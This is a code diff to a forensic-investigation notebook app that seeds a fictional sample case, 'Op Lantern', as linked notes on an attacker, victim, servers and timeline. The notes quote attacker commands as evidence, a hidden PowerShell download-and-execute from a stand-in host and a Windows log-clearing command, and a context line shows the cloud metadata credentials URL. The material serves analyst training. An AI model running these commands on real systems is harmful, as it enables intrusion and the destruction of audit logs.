@@ -11,9 +11,9 @@ const NB_MAX_FILE = 15 * 1024 * 1024;
 
 /* ---------- data ---------- */
 function ensureNB(){
-  if(DB.nb && Array.isArray(DB.nb.books)){ if(!ensureNB.j){ ensureNB.j = true; nbJournalApply(); } return DB.nb; }
+  if(DB.nb && Array.isArray(DB.nb.books)){ if(!ensureNB.j){ ensureNB.j = true; nbJournalApply(); try{ nbVaultMigrate(); }catch(e){} } return DB.nb; }
   DB.nb = {books:[], sections:[], pages:[], media:{}, cards:{}};
-  if(DB.sample) nbSeed();
+  if(DB.sample){ nbSeed(); DB.prefs.nbVault = 1; }
   return DB.nb;
 }
 const nbBook = id => DB.nb.books.find(b => b.id === id);
@@ -699,6 +699,7 @@ http://169.254.169.254/latest/meta-data/iam/security-credentials/&lt;role&gt;</p
   mk(df, wa, 'Prefetch and Amcache', `<p>Two places that show programs ran — or at least existed — on a Windows host.</p><table><tr><th>Artefact</th><th>Where</th><th>Tells you</th></tr><tr><td>Prefetch</td><td>C:\\Windows\\Prefetch\\*.pf</td><td>Run count, last 8 run times (Windows 8 and later), files loaded</td></tr><tr><td>Amcache</td><td>C:\\Windows\\appcompat\\Programs\\Amcache.hve</td><td>Path, SHA-1 and first-seen time of programs</td></tr></table><pre>PECmd.exe -d C:\\Windows\\Prefetch --csv out
 AmcacheParser.exe -f Amcache.hve --csv out</pre><div class="nb-call"><p><b>Careful:</b> an Amcache entry alone does not prove a program ran. Back it up with Prefetch, ShimCache or event logs.</p></div><p>Q: How many last-run times does a Windows 10 prefetch file keep?</p><p>A: Eight.</p><p>Q: Which hash does Amcache record for a file?</p><p>A: SHA-1</p>`, {tags:['dfir', 'windows', 'execution'], src:'FOR500 notes', updated:T0 - 1 * NB_DAY});
   nbCaseNotesSeed();
+  nbVaultSeed();
   // some cards already reviewed, so progress shows
   for(const p of N.pages) nbInfo(p).cards.forEach((k, i) => { if(p.id !== kr.id && i % 2 === 0) N.cards[k.key] = {reps:2, ivl:6, ease:2.5, lapses:0, due:T0 + (3 + i) * NB_DAY}; });
 }
@@ -725,6 +726,64 @@ function nbCaseNotesSeed(){
 <h2>Who is behind it</h2><ul><li>Same server (198.51.100.23) served the second stage and, earlier, a refund-scam portal.</li><li>Posting hours of @n1ghtlamp and the scam accounts overlap — check the hours chart before saying more.</li></ul>
 <h2>Open</h2><ul class="nb-check"><li class="done">Isolate WS-FIN-07</li><li>Image DC01 memory</li><li>Was anything taken in the 6 KB beacon?</li></ul>${study.length ? `<h2>Study notes this case uses</h2><ul>${study.map(([p, why]) => `<li>${wl('page:' + p.id, esc(p.title))} — ${why}</li>`).join('')}</ul>` : ''}
 <div class="nb-call"><p><b>For the report:</b> keep the attribution as a lead with its evidence; shared hosting alone proves nothing.</p></div>`, {tags:['op-lantern', 'intrusion', 'attribution'], src:'Case notes'});
+}
+
+/* An investigation kept the way people keep an Obsidian vault: a start page that maps everything, one page per person,
+   account, server and technique, a dated page per day of work, and [[links]] everywhere — to each other, to the case,
+   its vault entries, its evidence and its indicators. Open the graph to see the web this makes; switch on "Cases,
+   evidence & indicators" to see the case's own data hang off the notes. Added once to workspaces with the Op Lantern
+   sample; delete the notebook and it stays deleted. */
+function nbVaultSeed(){
+  if(!DB.cases.some(c => c.id === 'c-lantern')) return null;
+  const T0 = Date.now(), N = DB.nb;
+  const bk = nbNewBook({name:'Op Lantern vault', kind:'Other', color:'#db2777', sample:true, created:T0 - 12 * NB_DAY});
+  const S = {}; for(const n of ['Start here', 'People & accounts', 'Infrastructure', 'Techniques', 'Daily notes']) S[n] = nbNewSec(bk.id, n);
+  const plan = [['Start here', 'Op Lantern — start here'], ['Start here', 'Open questions'],
+    ['People & accounts', 'Operator — @n1ghtlamp'], ['People & accounts', 'Victim — Jordan Okafor'], ['People & accounts', 'The refund-scam crew'],
+    ['Infrastructure', 'C2 server — 203.0.113.47'], ['Infrastructure', 'Staging server — 198.51.100.23'], ['Infrastructure', 'update-lamp.test'], ['Infrastructure', 'lantern-invoice.example'], ['Infrastructure', 'Bitcoin wallet bc1qxy…0wlh'],
+    ['Techniques', 'Invoice LNK → PowerShell'], ['Techniques', 'Beacon every 60 seconds'], ['Techniques', 'Clearing the logs'], ['Techniques', 'Lamp loader (malware family)'],
+    ['Daily notes', '2026-03-04'], ['Daily notes', '2026-09-14'], ['Daily notes', '2026-09-15'], ['Daily notes', '2026-09-16 — handover']];
+  const P = {}; plan.forEach(([sec, t], i) => { P[t] = nbNewPage(S[sec].id, {title:t, sample:true, created:T0 - (12 - i * .5) * NB_DAY, updated:T0 - (9 - i * .4) * NB_DAY}); });
+  const wl = (v, t) => `<a class="nb-wl" data-wl="${v}" contenteditable="false">${esc(t)}</a>`, pg = t => P[t] ? wl('page:' + P[t].id, t) : wl('new:' + t, t);
+  const study = t => { const x = N.pages.find(p => p.title === t); return x ? wl('page:' + x.id, t) : wl('new:' + t, t); };
+  const ent = (k, v) => wl('ent:' + k + ':' + v, v), en = (id, t) => wl('entry:' + id, t), rec = (id, t) => wl('record:' + id, t), cs = wl('case:c-lantern', 'Op Lantern');
+  const H = {
+    'Op Lantern — start here':`<p>Map of everything in ${cs}. Each line is a page; open the <b>graph</b> to see how they hang together.</p>
+<h2>Who</h2><ul><li>${pg('Operator — @n1ghtlamp')} — sells the loader, runs the C2</li><li>${pg('Victim — Jordan Okafor')} — opened the invoice</li><li>${pg('The refund-scam crew')} — same servers, earlier in the year</li></ul>
+<h2>Where</h2><ul><li>${pg('C2 server — 203.0.113.47')}</li><li>${pg('Staging server — 198.51.100.23')}</li><li>${pg('update-lamp.test')} · ${pg('lantern-invoice.example')}</li><li>${pg('Bitcoin wallet bc1qxy…0wlh')}</li></ul>
+<h2>How</h2><ul><li>${pg('Invoice LNK → PowerShell')} → ${pg('Beacon every 60 seconds')} → ${study('Pass-the-hash')} → ${pg('Clearing the logs')}</li><li>${pg('Lamp loader (malware family)')}</li></ul>
+<h2>When</h2><ul><li>${pg('2026-03-04')} — the scam portal is live</li><li>${pg('2026-09-14')} — intrusion day</li><li>${pg('2026-09-15')} — the forum post</li><li>${pg('2026-09-16 — handover')}</li></ul>
+<p>Still unanswered: ${pg('Open questions')}.</p>`,
+    'Open questions':`<p>What ${cs} cannot say yet, and what would settle it.</p><ul class="nb-check"><li>Is the person behind ${pg('Operator — @n1ghtlamp')} the same as ${pg('The refund-scam crew')}? Needs more than shared hosting.</li><li class="done">Did ${en('v-hash', 'svchost.exe')} run on WS-FIN-07? Yes — see ${study('Prefetch and Amcache')}.</li><li>Was anything taken in the 6 KB the beacon sent? See ${pg('Beacon every 60 seconds')}.</li><li>Who paid into ${pg('Bitcoin wallet bc1qxy…0wlh')}?</li><li>Was ${wl('new:Kerberos delegation abuse', 'Kerberos delegation abuse')} used to reach DC01 as well?</li></ul>`,
+    'Operator — @n1ghtlamp':`<p>Vault: ${en('v-handle', '@n1ghtlamp')} · ${en('v-actor', 'Operator behind @n1ghtlamp')} · alias ${en('v-alias', 'lampmaker')}.</p>
+<h2>What we know</h2><ul><li>Sells ${pg('Lamp loader (malware family)')} on ${en('v-forum', 'forum.example')} — ${rec('r-forum', 'the forum post')} (${pg('2026-09-15')}).</li><li>Contact e-mail ${ent('email', 'n1ghtlamp@mail.example')}, the same one in the WHOIS for ${pg('lantern-invoice.example')} — ${rec('r-whois', 'WHOIS record')}.</li><li>Takes payment to ${pg('Bitcoin wallet bc1qxy…0wlh')}.</li></ul>
+<div class="nb-call"><p><b>Careful:</b> the handle, the e-mail and the wallet tie together; a <i>person</i> behind them is still a lead. See ${pg('Open questions')}.</p></div>`,
+    'Victim — Jordan Okafor':`<p>Vault: ${en('v-victim', 'Jordan Okafor')}, finance team, WS-FIN-07.</p><ul><li>Received the e-mail from ${ent('email', 'billing@lantern-invoice.example')} — ${rec('r-mail', 'the e-mail')}.</li><li>Opened ${en('v-lnk', 'Invoice_4471.pdf.lnk')} on ${pg('2026-09-14')} — ${rec('r-lnk', 'LNK analysis')}.</li><li>What happened next: ${pg('Invoice LNK → PowerShell')}.</li></ul>`,
+    'The refund-scam crew':`<p>Earlier in the year, the same ${pg('Staging server — 198.51.100.23')} hosted a "refund portal" that took card details (${pg('2026-03-04')}).</p><ul><li>Posting hours overlap with ${pg('Operator — @n1ghtlamp')} — compare in Infrastructure → Accounts before saying more.</li><li>Money went to wallets the ${pg('Bitcoin wallet bc1qxy…0wlh')} later received from.</li></ul>`,
+    'C2 server — 203.0.113.47':`<p>Vault: ${en('v-ip1', '203.0.113.47')} · indicator ${ent('ipv4', '203.0.113.47')} · port 4444/tcp.</p><ul><li>The fake svchost.exe called it ${pg('Beacon every 60 seconds')} — ${rec('r-c2a', 'firewall and Sysmon records')}.</li><li>Answers for ${pg('update-lamp.test')}.</li><li>Run by ${pg('Operator — @n1ghtlamp')}.</li></ul>`,
+    'Staging server — 198.51.100.23':`<p>Vault: ${en('v-ip2', '198.51.100.23')} · indicator ${ent('ipv4', '198.51.100.23')}.</p><ul><li>Served the second stage <code>/s.ps1</code> — ${pg('Invoice LNK → PowerShell')}, ${rec('r-dns', 'DNS answers')}.</li><li>Hosted the refund portal on ${pg('2026-03-04')} — ${pg('The refund-scam crew')}.</li><li>Shared hosting proves nothing by itself.</li></ul>`,
+    'update-lamp.test':`<p>Vault: ${en('v-dom2', 'update-lamp.test')} · indicator ${ent('domain', 'update-lamp.test')}.</p><p>Resolves to ${pg('C2 server — 203.0.113.47')}; the PowerShell pulled ${en('v-url', 'http://update-lamp.test/s.ps1')} from it.</p>`,
+    'lantern-invoice.example':`<p>Vault: ${en('v-dom1', 'lantern-invoice.example')} · indicator ${ent('domain', 'lantern-invoice.example')}. Registered 2026-09-01 at ${en('v-reg', 'Example Registrar Inc.')}, two weeks before ${pg('2026-09-14')}.</p><p>The registrant e-mail is the one ${pg('Operator — @n1ghtlamp')} uses — ${rec('r-whois', 'WHOIS record')}. The registrant address ${en('v-loc', '12 Sample Street')} is almost certainly false.</p>`,
+    'Bitcoin wallet bc1qxy…0wlh':`<p>Vault: ${en('v-btc', 'bc1qxy…0wlh')} · ${rec('r-wallet', 'wallet record')}. 0.42 BTC in.</p><ul><li>Advertised by ${pg('Operator — @n1ghtlamp')}.</li><li>Follow the money in the case's Infrastructure tab; links back to ${pg('The refund-scam crew')}.</li></ul>`,
+    'Invoice LNK → PowerShell':`<p>${en('v-lnk', 'Invoice_4471.pdf.lnk')} runs <code>powershell -w hidden -c iwr http://update-lamp.test/s.ps1 | iex</code> — ${rec('r-ps', 'the PowerShell record')}.</p><ul><li>Delivered by ${pg('lantern-invoice.example')} to ${pg('Victim — Jordan Okafor')}.</li><li>Drops ${en('v-hash', 'svchost.exe')} (${rec('r-drop', 'the drop')}), which then does ${pg('Beacon every 60 seconds')}.</li><li>Background: ${study('Prefetch and Amcache')} proves it ran.</li></ul>`,
+    'Beacon every 60 seconds':`<p>The fake svchost.exe calls ${pg('C2 server — 203.0.113.47')} about every 58 seconds — the rhythm of an implant, not a person. In the timeline's Explorer, the insight "Regular call-home traffic" finds it.</p><p>Part of ${pg('Lamp loader (malware family)')}.</p>`,
+    'Clearing the logs':`<p>On ${pg('2026-09-14')} the attacker ran <code>wevtutil cl Security</code> on DC01 at 14:40, after reaching it with ${study('Pass-the-hash')}. Expect a gap in DC01's logs after that time.</p>`,
+    'Lamp loader (malware family)':`<p>Vault: ${en('v-fam', 'Lamp loader')}. Sold by ${pg('Operator — @n1ghtlamp')}; seen here as ${pg('Invoice LNK → PowerShell')} and ${pg('Beacon every 60 seconds')}.</p>`,
+    '2026-03-04':`<p>The refund portal on ${pg('Staging server — 198.51.100.23')} is live. Victims report paying a "processing fee". See ${pg('The refund-scam crew')}.</p>`,
+    '2026-09-14':`<p>Intrusion day in ${cs}.</p><ul><li>08:52 the e-mail from ${pg('lantern-invoice.example')} arrives; 08:57 ${pg('Victim — Jordan Okafor')} opens the LNK — ${pg('Invoice LNK → PowerShell')}.</li><li>08:59 ${pg('Beacon every 60 seconds')} starts to ${pg('C2 server — 203.0.113.47')}.</li><li>14:31 svc_backup on DC01 — ${study('Pass-the-hash')}; 14:40 ${pg('Clearing the logs')}.</li></ul>`,
+    '2026-09-15':`<p>Found ${rec('r-forum', 'the forum post')} by ${pg('Operator — @n1ghtlamp')} selling ${pg('Lamp loader (malware family)')}; its wallet is ${pg('Bitcoin wallet bc1qxy…0wlh')}.</p>`,
+    '2026-09-16 — handover':`<p>Handed over to the client. Still open: ${pg('Open questions')}. Start from ${pg('Op Lantern — start here')}.</p><ul class="nb-check"><li class="done">Isolate WS-FIN-07</li><li>Image DC01 memory</li><li>Report with the attribution kept as a lead</li></ul>`,
+  };
+  for(const [t, h] of Object.entries(H)) if(P[t]){ P[t].html = nbClean(h); }
+  const tag = {'Daily notes':['daily'], Techniques:['technique'], Infrastructure:['infrastructure'], 'People & accounts':['person'], 'Start here':['map']};
+  plan.forEach(([sec, t]) => { P[t].tags = ['op-lantern', ...(tag[sec] || [])]; });
+  return bk;
+}
+/* a workspace that keeps the sample data gets the vault once; delete it and it stays deleted */
+function nbVaultMigrate(){
+  if(DB.prefs.nbVault || !DB.nb || !DB.cases.some(c => c.id === 'c-lantern' && c.sample)) return;
+  DB.prefs.nbVault = 1;
+  if(!DB.nb.books.some(b => b.name === 'Op Lantern vault') && nbVaultSeed() && typeof save === 'function') save();
 }
 
 /* ---------- backups, encryption and imported data ---------- */
